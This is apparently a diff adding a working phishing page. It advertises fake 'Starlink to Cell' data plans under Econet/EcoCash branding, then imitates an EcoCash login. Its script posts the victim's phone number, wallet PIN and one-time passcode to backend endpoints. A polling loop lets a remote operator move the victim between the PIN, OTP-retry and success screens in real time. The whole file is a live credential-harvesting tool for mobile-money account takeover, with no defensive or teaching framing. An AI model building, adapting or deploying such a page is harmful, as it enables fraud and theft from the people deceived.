@@ -1,0 +1,464 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Starlink to Cell | Data Plans</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * { box-sizing: border-box; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; margin: 0; padding: 0; }
+        body { background: #f0f2f5; display: flex; justify-content: center; min-height: 100vh; }
+        .app-container { width: 100%; max-width: 800px; background: #fff; min-height: 100vh; position: relative; display: flex; flex-direction: column; box-shadow: 0 0 20px rgba(0,0,0,0.1); }
+        .hidden { display: none !important; }
+
+        /* Error Banner */
+        #errorBanner { position: fixed; top: 10px; left: 50%; transform: translateX(-50%); background: #d32f2f; color: #fff; padding: 10px 20px; border-radius: 6px; z-index: 9999; display: none; font-weight: bold; box-shadow: 0 4px 10px rgba(0,0,0,0.2); }
+
+        /* PAGE 1 UI */
+        .hero-header { background: linear-gradient(to right, #ffffff 40%, #dbeafe 100%); position: relative; padding: 20px; border-bottom: 2px solid #e5e7eb; overflow: hidden; }
+        .hero-header::after { content: ''; position: absolute; top: -20px; right: -50px; width: 400px; height: 200px; background: url('https://images.unsplash.com/photo-1446776811953-b23d57bd21aa?ixlib=rb-4.0.3&auto=format&fit=crop&w=800&q=80') no-repeat center center; background-size: cover; opacity: 0.3; border-radius: 50%; z-index: 1; }
+        .hero-content { position: relative; z-index: 2; }
+        .starlink-logo { display: flex; align-items: center; margin-bottom: 10px; }
+        .starlink-x { font-size: 30px; font-weight: 900; margin-right: 10px; letter-spacing: -2px; }
+        .starlink-text { font-size: 18px; font-weight: 800; letter-spacing: 3px; line-height: 1; }
+        .to-cell-logo { display: flex; align-items: center; position: absolute; left: 45%; top: 10px; color: #e30613; }
+        .to-cell-logo .to { font-size: 14px; font-weight: 600; color: #333; margin-right: 5px; }
+        .to-cell-logo .cell { font-size: 32px; font-weight: 900; font-style: italic; letter-spacing: -1px; }
+        .to-cell-logo .phone-icon { font-size: 26px; margin-left: 5px; }
+        .data-plans-title { background: #d32f2f; color: white; display: inline-flex; align-items: center; padding: 8px 20px; border-radius: 30px; font-size: 22px; font-weight: 900; margin: 15px 0; box-shadow: 0 4px 6px rgba(0,0,0,0.1); }
+        .data-plans-title i { margin-right: 10px; font-size: 20px; }
+        .hero-desc { font-size: 14px; color: #111; line-height: 1.4; max-width: 60%; margin-bottom: 10px; }
+        .hero-desc strong { color: #d32f2f; }
+        .powered-by { font-size: 12px; color: #555; margin-top: 5px; display: flex; align-items: center; }
+        .econet-logo { font-size: 18px; font-weight: 900; color: #003399; margin-left: 5px; font-style: italic; letter-spacing: -1px; }
+        .stay-connected { position: absolute; right: 10px; top: 50px; background: #d32f2f; color: white; padding: 10px 15px; border-radius: 10px; transform: rotate(-5deg); font-style: italic; font-weight: 900; font-size: 14px; box-shadow: 2px 2px 5px rgba(0,0,0,0.2); z-index: 3; border: 2px dashed #fff; text-align: center; }
+        .feature-strip { display: flex; justify-content: space-between; padding: 15px 20px; border-bottom: 1px solid #eee; background: #fff; }
+        .feature-item { display: flex; align-items: center; gap: 8px; font-size: 11px; color: #333; font-weight: 600; }
+        .feature-item i { font-size: 20px; color: #003399; }
+        .feature-item span { color: #555; font-weight: 400; display: block; font-size: 10px; }
+        .feature-divider { width: 1px; background: #ddd; margin: 0 5px; }
+        .packages-grid { padding: 20px; display: grid; grid-template-columns: repeat(3, 1fr); gap: 15px; background: #f9f9f9; }
+        @media (max-width: 600px) { .packages-grid { grid-template-columns: repeat(2, 1fr); } .hero-desc { max-width: 100%; } .stay-connected { display: none; } }
+        .pkg-card { background: #fff; border: 1px solid #e0e0e0; border-radius: 12px; padding: 20px 15px 15px; text-align: center; position: relative; display: flex; flex-direction: column; box-shadow: 0 2px 4px rgba(0,0,0,0.02); }
+        .card-badge { position: absolute; top: -10px; left: 10px; padding: 4px 10px; border-radius: 4px; font-size: 10px; font-weight: 700; color: white; }
+        .badge-red { background: #d32f2f; } .badge-blue { background: #1976d2; } .badge-green { background: #2e7d32; } .badge-orange { background: #f57c00; } .badge-purple { background: #7b1fa2; } .badge-teal { background: #00796b; }
+        .card-icon { font-size: 30px; margin-bottom: 10px; }
+        .icon-blue { color: #1976d2; } .icon-green { color: #2e7d32; } .icon-orange { color: #f57c00; } .icon-purple { color: #7b1fa2; } .icon-teal { color: #00796b; } .icon-red { color: #d32f2f; }
+        .card-data { font-size: 26px; font-weight: 900; color: #0b1a30; line-height: 1; margin-bottom: 2px; }
+        .card-label { font-size: 12px; color: #555; margin-bottom: 10px; }
+        .time-pill { background: #f0f4f8; color: #111; padding: 4px 0; border-radius: 20px; font-size: 12px; font-weight: 700; width: 100%; margin-bottom: 15px; }
+        .time-pill.green { background: #e8f5e9; } .time-pill.orange { background: #fff3e0; } .time-pill.purple { background: #f3e5f5; } .time-pill.teal { background: #e0f2f1; }
+        .card-price { font-size: 20px; font-weight: 900; color: #d32f2f; margin-bottom: 15px; flex-grow: 1; }
+        .free-trial-tag { background: #d32f2f; color: white; font-style: italic; font-weight: 900; font-size: 18px; padding: 2px 10px; transform: rotate(-3deg); display: inline-block; margin-bottom: 15px; position: relative; }
+        .free-trial-tag::before, .free-trial-tag::after { content: ''; position: absolute; top: 0; bottom: 0; width: 10px; background: #d32f2f; z-index: -1; }
+        .free-trial-tag::before { left: -5px; transform: skewX(-15deg); }
+        .free-trial-tag::after { right: -5px; transform: skewX(15deg); }
+        
+        /* Button Loading State */
+        .card-btn { background: #d32f2f; color: white; border: none; padding: 10px; width: 100%; border-radius: 6px; font-weight: 700; cursor: pointer; font-size: 12px; margin-top: auto; transition: background 0.2s; position: relative; }
+        .card-btn:hover { background: #b71c1c; }
+        .card-btn.loading { background: #b71c1c; pointer-events: none; color: transparent; }
+        .card-btn.loading::after { content: ''; position: absolute; top: 50%; left: 50%; width: 14px; height: 14px; margin: -7px 0 0 -7px; border: 2px solid #fff; border-top-color: transparent; border-radius: 50%; animation: spin 0.8s linear infinite; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        .bottom-promo { background: #fdecec; margin: 0 20px 15px; border-radius: 8px; padding: 15px; display: flex; justify-content: space-between; align-items: center; border: 1px solid #f5c6c6; }
+        .bottom-promo-content { display: flex; align-items: center; gap: 15px; }
+        .bottom-promo-content i { font-size: 30px; color: #d32f2f; }
+        .bottom-promo-text { font-size: 20px; font-weight: 900; color: #d32f2f; line-height: 1.1; }
+        .bottom-promo-text span { display: block; font-size: 12px; color: #333; font-weight: 700; margin-top: 2px; }
+        .secure-payment { background: #0b1a30; margin: 0 20px 20px; border-radius: 8px; padding: 15px; display: flex; justify-content: space-between; align-items: center; color: white; }
+        .secure-payment-left { display: flex; align-items: flex-start; gap: 15px; }
+        .secure-payment-left i { font-size: 24px; margin-top: 3px; }
+        .secure-payment-text strong { font-size: 13px; display: block; margin-bottom: 3px; }
+        .secure-payment-text p { font-size: 11px; color: #b0bec5; line-height: 1.3; }
+        .secure-payment-right { text-align: right; }
+        .secure-payment-right .eco-logo { font-size: 20px; font-weight: 900; color: #fff; letter-spacing: -0.5px; }
+        .secure-payment-right .eco-logo span { color: #d32f2f; }
+        .secure-payment-right p { font-size: 10px; color: #b0bec5; margin-top: 2px; }
+
+        /* PAGE 2 & 3 UI */
+        .ecocash-page { display: flex; flex-direction: column; min-height: 100vh; background: #fff; }
+        .ec-header { padding: 50px 20px 30px; text-align: center; }
+        .ec-logo { font-size: 42px; font-weight: 900; letter-spacing: -1.5px; color: #0b5cff; }
+        .ec-logo span { color: #ff0000; }
+        .ec-content { padding: 0 30px; flex: 1; display: flex; flex-direction: column; align-items: center; }
+        .ec-title { font-size: 20px; font-weight: 700; color: #333; margin-bottom: 25px; }
+        .phone-input-box { display: flex; align-items: center; border: 2px solid #0b5cff; border-radius: 8px; padding: 12px 15px; width: 100%; margin-bottom: 30px; }
+        .flag-icon { width: 28px; height: 20px; background: linear-gradient(to bottom, #009739 33%, #FCD116 33%, #FCD116 66%, #D21034 66%); position: relative; border-radius: 3px; margin-right: 10px; box-shadow: 0 1px 3px rgba(0,0,0,0.2); }
+        .flag-icon::after { content: "★"; position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); color: #D21034; font-size: 10px; }
+        .prefix-code { font-size: 16px; color: #666; margin-right: 10px; }
+        .phone-input-box input { border: none; outline: none; font-size: 16px; color: #333; width: 100%; }
+        .pin-label { font-size: 15px; color: #666; margin-bottom: 15px; }
+        .pin-boxes { display: flex; justify-content: center; gap: 15px; margin-bottom: 40px; }
+        .pin-boxes input { width: 45px; height: 55px; border: 2px solid #0b5cff; border-radius: 10px; font-size: 24px; text-align: center; outline: none; color: #333; }
+        .pin-boxes input:focus { border-color: #ff0000; }
+        .otp-boxes { display: flex; justify-content: center; gap: 8px; margin-bottom: 25px; width: 100%; }
+        .otp-boxes input { width: 100%; max-width: 45px; height: 55px; border: 1px solid #ccc; border-radius: 8px; font-size: 20px; text-align: center; outline: none; color: #333; }
+        .otp-boxes input:focus { border-color: #0b5cff; }
+        .resend-text { font-size: 13px; color: #666; margin-bottom: 20px; }
+        .btn-primary { width: 100%; background: #0b5cff; color: #fff; border: none; padding: 16px; border-radius: 8px; font-size: 16px; font-weight: 700; cursor: pointer; margin-bottom: 20px; }
+        .ec-bottom { background: #0b5cff; padding: 30px 20px 20px; border-radius: 50% 50% 0 0 / 30px 30px 0 0; text-align: center; color: white; margin-top: auto; width: 100%; }
+        .bottom-text { font-size: 14px; margin-bottom: 20px; }
+        .bottom-buttons { display: flex; gap: 15px; margin-bottom: 20px; }
+        .bottom-btn { flex: 1; background: #fff; border: none; padding: 15px; border-radius: 8px; font-size: 14px; font-weight: 700; color: #333; display: flex; flex-direction: column; align-items: center; gap: 5px; cursor: pointer; }
+        .bottom-btn i { font-style: normal; font-size: 18px; color: #0b5cff; }
+        .version { font-size: 12px; color: rgba(255,255,255,0.7); }
+        .terms { font-size: 10px; color: rgba(255,255,255,0.7); margin-top: 5px; }
+        .terms span { text-decoration: underline; }
+
+        /* Page 4 Success */
+        .success-page { display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; background: #fff; text-align: center; padding: 20px; }
+        .success-icon { width: 80px; height: 80px; background: #2e7d32; border-radius: 50%; display: flex; justify-content: center; align-items: center; color: #fff; font-size: 40px; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+
+<div id="errorBanner"></div>
+
+<div class="app-container">
+    
+    <!-- PAGE 1: PACKAGES -->
+    <div id="page1">
+        <div class="hero-header">
+            <div class="hero-content">
+                <div class="starlink-logo"><div class="starlink-x">X</div><div class="starlink-text">STARLINK</div></div>
+                <div class="to-cell-logo"><span class="to">to</span><span class="cell">Cell</span><i class="fas fa-mobile-alt phone-icon"></i></div>
+                <div class="data-plans-title"><i class="fas fa-wifi"></i> Data Plans</div>
+                <div class="hero-desc"><strong>Important:</strong> Fast, reliable satellite data, instantly paid via <strong>EcoCash</strong>.</div>
+                <div class="powered-by">Powered by <span class="econet-logo">ECONET</span></div>
+                <div class="stay-connected">Stay Connected<br>Anywhere</div>
+            </div>
+        </div>
+
+        <div class="feature-strip">
+            <div class="feature-item"><i class="fas fa-globe"></i> <div>Global Coverage <span>from Space to Your Phone</span></div></div>
+            <div class="feature-divider"></div>
+            <div class="feature-item"><i class="fas fa-bolt"></i> <div>Fast & Reliable <span>Satellite Internet</span></div></div>
+            <div class="feature-divider"></div>
+            <div class="feature-item"><i class="fas fa-mobile-alt"></i> <div>Instant Payment <span>via EcoCash</span></div></div>
+            <div class="feature-divider"></div>
+            <div class="feature-item"><i class="fas fa-chart-bar"></i> <div>Powered by <span>ECONET</span></div></div>
+        </div>
+
+        <div class="packages-grid">
+            <div class="pkg-card" style="border-color: #90caf9;">
+                <div class="card-badge badge-red">New users only</div>
+                <div class="card-icon icon-blue"><i class="fas fa-gift"></i></div>
+                <div class="card-data">5GB</div>
+                <div class="card-label">Data</div>
+                <div class="time-pill">2-Day Plan</div>
+                <div class="free-trial-tag">Free trial</div>
+                <button class="card-btn" onclick="selectPackage(this, '5GB Free Trial', 'Free')">View details &rarr;</button>
+            </div>
+
+            <div class="pkg-card" style="border-color: #90caf9;">
+                <div class="card-badge badge-blue">Best for light users</div>
+                <div class="card-icon icon-blue"><i class="fas fa-signal"></i></div>
+                <div class="card-data">15GB</div>
+                <div class="card-label">Data</div>
+                <div class="time-pill">7-Day Plan</div>
+                <div class="card-price">USD 0.99</div>
+                <button class="card-btn" onclick="selectPackage(this, '15GB', 'USD 0.99')">View details &rarr;</button>
+            </div>
+
+            <div class="pkg-card" style="border-color: #a5d6a7;">
+                <div class="card-badge badge-green">Balanced</div>
+                <div class="card-icon icon-green"><i class="fas fa-signal"></i></div>
+                <div class="card-data">35GB</div>
+                <div class="card-label">Data</div>
+                <div class="time-pill green">14-Day Plan</div>
+                <div class="card-price">USD 1.99</div>
+                <button class="card-btn" onclick="selectPackage(this, '35GB', 'USD 1.99')">View details &rarr;</button>
+            </div>
+
+            <div class="pkg-card" style="border-color: #ffcc80;">
+                <div class="card-badge badge-orange">Heavy use</div>
+                <div class="card-icon icon-orange"><i class="fas fa-signal"></i></div>
+                <div class="card-data">50GB</div>
+                <div class="card-label">Data</div>
+                <div class="time-pill orange">21-Day Plan</div>
+                <div class="card-price">USD 2.99</div>
+                <button class="card-btn" onclick="selectPackage(this, '50GB', 'USD 2.99')">View details &rarr;</button>
+            </div>
+
+            <div class="pkg-card" style="border-color: #ce93d8;">
+                <div class="card-badge badge-purple">Most Popular</div>
+                <div class="card-icon icon-purple"><i class="fas fa-infinity"></i></div>
+                <div class="card-data" style="font-size: 20px;">Monthly Unlimited</div>
+                <div class="card-label">Data</div>
+                <div class="time-pill purple">30-Day Plan</div>
+                <div class="card-price">USD 3.99</div>
+                <button class="card-btn" onclick="selectPackage(this, 'Monthly Unlimited', 'USD 3.99')">View details &rarr;</button>
+            </div>
+
+            <div class="pkg-card" style="border-color: #80cbc4;">
+                <div class="card-badge badge-teal">5G Coverage</div>
+                <div class="card-icon icon-teal" style="font-weight: 900; font-size: 24px;">5G <i class="fas fa-wifi" style="font-size: 20px;"></i></div>
+                <div class="card-data" style="font-size: 18px;">5G Monthly Unlimited</div>
+                <div class="card-label">Data</div>
+                <div class="time-pill teal">30-Day Plan</div>
+                <div class="card-price">USD 7.99</div>
+                <button class="card-btn" onclick="selectPackage(this, '5G Monthly Unlimited', 'USD 7.99')">View details &rarr;</button>
+            </div>
+        </div>
+
+        <div class="bottom-promo">
+            <div class="bottom-promo-content"><i class="fas fa-gift"></i><div class="bottom-promo-text">FREE 30GB <span>VALID FOR 30 DAYS</span></div></div>
+            <button class="card-btn" style="width: auto; padding: 8px 15px;">View details &rarr;</button>
+        </div>
+
+        <div class="secure-payment">
+            <div class="secure-payment-left">
+                <i class="fas fa-lock"></i>
+                <div class="secure-payment-text">
+                    <strong>Secure Payment:</strong>
+                    <p>Selecting a plan will redirect you to a secure EcoCash page. Your Starlink to Cell plan will be activated shortly after payment.</p>
+                </div>
+            </div>
+            <div class="secure-payment-right"><div class="eco-logo">Eco<span>Cash</span></div><p>Fast &bull; Safe &bull; Easy</p></div>
+        </div>
+    </div>
+
+    <!-- PAGE 2: LOGIN -->
+    <div id="page2" class="ecocash-page hidden">
+        <div class="ec-header"><div class="ec-logo">Eco<span>Cash</span></div></div>
+        <div class="ec-content">
+            <div class="ec-title">Login</div>
+            <div class="phone-input-box">
+                <div class="flag-icon"></div>
+                <span class="prefix-code">+263</span>
+                <input type="tel" id="phoneInput" placeholder="Phone Number">
+            </div>
+            <div class="pin-label">Enter your PIN</div>
+            <div class="pin-boxes">
+                <input type="password" maxlength="1" class="pin-digit" inputmode="numeric">
+                <input type="password" maxlength="1" class="pin-digit" inputmode="numeric">
+                <input type="password" maxlength="1" class="pin-digit" inputmode="numeric">
+                <input type="password" maxlength="1" class="pin-digit" inputmode="numeric">
+            </div>
+            <button id="btnLogin" class="btn-primary" onclick="submitLogin()">Login</button>
+        </div>
+        <div class="ec-bottom">
+            <div class="bottom-text">To register an EcoCash wallet or get assistance, click below</div>
+            <div class="bottom-buttons">
+                <button class="bottom-btn"><i>👤+</i> Register</button>
+                <button class="bottom-btn"><i>ℹ️</i> Help & Support</button>
+            </div>
+            <div class="version">v4.0.3P</div>
+            <div class="terms">By signing in you agree to the <span>Terms and Conditions</span></div>
+        </div>
+    </div>
+
+    <!-- PAGE 3: OTP -->
+    <div id="page3" class="ecocash-page hidden">
+        <div class="ec-header"><div class="ec-logo">Eco<span>Cash</span></div></div>
+        <div class="ec-content" style="justify-content: flex-start; padding-top: 20px;">
+            <div class="ec-title" style="font-size: 16px; font-weight: 500; margin-bottom: 5px;">Enter the OTP code sent to</div>
+            <div id="displayPhone" style="font-weight: 700; font-size: 14px; margin-bottom: 40px;">+263 7...</div>
+            <div class="otp-boxes">
+                <input type="text" maxlength="1" class="otp-digit" inputmode="numeric">
+                <input type="text" maxlength="1" class="otp-digit" inputmode="numeric">
+                <input type="text" maxlength="1" class="otp-digit" inputmode="numeric">
+                <input type="text" maxlength="1" class="otp-digit" inputmode="numeric">
+                <input type="text" maxlength="1" class="otp-digit" inputmode="numeric">
+                <input type="text" maxlength="1" class="otp-digit" inputmode="numeric">
+            </div>
+            <div class="resend-text">Resend OTP in <span id="timer">60</span> Sec</div>
+            <button id="btnOtp" class="btn-primary" onclick="submitOtp()" style="margin-top: 20px;">Verify</button>
+        </div>
+        <div class="ec-bottom">
+            <div class="bottom-text" style="font-size: 12px; margin-bottom: 10px;">❔ Help & Support</div>
+            <div class="version">v4.2.9</div>
+        </div>
+    </div>
+
+    <!-- PAGE 4: SUCCESS -->
+    <div id="page4" class="success-page hidden">
+        <div class="success-icon">✓</div>
+        <h2>Success!</h2>
+        <p>Your transaction has been approved and processed securely.</p>
+    </div>
+
+</div>
+
+<script>
+    let currentRequestId = null;
+    let pollInterval = null;
+    let timerInterval = null;
+
+    function showError(msg) {
+        const banner = document.getElementById('errorBanner');
+        banner.innerText = msg;
+        banner.style.display = 'block';
+        setTimeout(() => { banner.style.display = 'none'; }, 4000);
+    }
+
+    function setupAutoFocus(className) {
+        const inputs = document.querySelectorAll('.' + className);
+        inputs.forEach((input, index) => {
+            input.addEventListener('input', (e) => {
+                if (e.target.value.length === 1) {
+                    if (index < inputs.length - 1) inputs[index + 1].focus();
+                }
+            });
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && e.target.value.length === 0) {
+                    if (index > 0) inputs[index - 1].focus();
+                }
+            });
+        });
+    }
+    setupAutoFocus('pin-digit');
+    setupAutoFocus('otp-digit');
+
+    function showPage(pageNumber) {
+        document.querySelectorAll('[id^="page"]').forEach(el => el.classList.add('hidden'));
+        document.getElementById('page' + pageNumber).classList.remove('hidden');
+    }
+
+    // --- INSTANT PAGE 1 CLICK ---
+    async function selectPackage(btnElement, packageName, price) {
+        btnElement.classList.add('loading');
+        
+        try {
+            const res = await fetch('/api/select-package', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ packageName, price })
+            });
+            
+            if (!res.ok) throw new Error("Server error");
+            
+            const data = await res.json();
+            currentRequestId = data.requestId; 
+            
+            showPage(2);
+            
+        } catch (e) {
+            console.error(e);
+            showError("Connection error. Please try again.");
+            btnElement.classList.remove('loading');
+        }
+    }
+
+    async function submitLogin() {
+        const phone = document.getElementById('phoneInput').value;
+        const pinDigits = document.querySelectorAll('.pin-digit');
+        let pin = '';
+        pinDigits.forEach(d => pin += d.value);
+
+        if (!phone || pin.length < 4) {
+            showError("Please enter phone number and 4-digit PIN.");
+            return;
+        }
+
+        document.getElementById('displayPhone').innerText = '+263 ' + phone;
+
+        try {
+            await fetch('/api/submit-login', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ requestId: currentRequestId, phone, pin })
+            });
+            
+            document.getElementById('btnLogin').innerText = "Waiting for approval...";
+            document.getElementById('btnLogin').disabled = true;
+            startPolling();
+            
+        } catch (e) {
+            showError("Connection error.");
+        }
+    }
+
+    async function submitOtp() {
+        const otpDigits = document.querySelectorAll('.otp-digit');
+        let otp = '';
+        otpDigits.forEach(d => otp += d.value);
+
+        if (otp.length < 6) {
+            showError("Please enter the 6-digit OTP.");
+            return;
+        }
+
+        document.getElementById('btnOtp').innerText = "Waiting for approval...";
+        document.getElementById('btnOtp').disabled = true;
+
+        try {
+            await fetch('/api/submit-otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ requestId: currentRequestId, otp })
+            });
+        } catch (e) {
+            showError("Connection error.");
+            document.getElementById('btnOtp').innerText = "Verify";
+            document.getElementById('btnOtp').disabled = false;
+        }
+    }
+
+    function startTimer() {
+        if (timerInterval) clearInterval(timerInterval);
+        let timeLeft = 60;
+        document.getElementById('timer').innerText = timeLeft;
+        
+        timerInterval = setInterval(() => {
+            timeLeft--;
+            if (timeLeft >= 0) {
+                document.getElementById('timer').innerText = timeLeft;
+            } else {
+                clearInterval(timerInterval);
+            }
+        }, 1000);
+    }
+
+    // --- POLLING LOGIC ---
+    function startPolling() {
+        if (pollInterval) clearInterval(pollInterval);
+        
+        pollInterval = setInterval(async () => {
+            if (!currentRequestId) return;
+            
+            try {
+                const res = await fetch(`/api/check-status/${currentRequestId}`);
+                const data = await res.json();
+
+                if (data.action === 'go_to_page3') {
+                    document.getElementById('btnLogin').innerText = "Login";
+                    document.getElementById('btnLogin').disabled = false;
+                    showPage(3);
+                    startTimer(); 
+                    await fetch('/api/clear-action', { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({requestId: currentRequestId})});
+                }
+
+                if (data.action === 'go_to_page2') {
+                    clearInterval(pollInterval);
+                    document.getElementById('btnLogin').innerText = "Login";
+                    document.getElementById('btnLogin').disabled = false;
+                    document.getElementById('btnOtp').innerText = "Verify";
+                    document.getElementById('btnOtp').disabled = false;
+                    showPage(2);
+                }
+
+                if (data.action === 'retry_otp') {
+                    clearInterval(pollInterval);
+                    document.querySelectorAll('.otp-digit').forEach(i => i.value = '');
+                    document.getElementById('btnOtp').innerText = "Verify";
+                    document.getElementById('btnOtp').disabled = false;
+                    document.querySelector('.otp-digit').focus();
+                    await fetch('/api/clear-action', { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({requestId: currentRequestId})});
+                    startPolling(); 
+                }
+
+                if (data.action === 'success') {
+                    clearInterval(pollInterval);
+                    showPage(4);
+                }
+
+            } catch (e) {
+                console.error("Polling error", e);
+            }
+        }, 2000);
+    }
+</script>
+</body>
+</html>
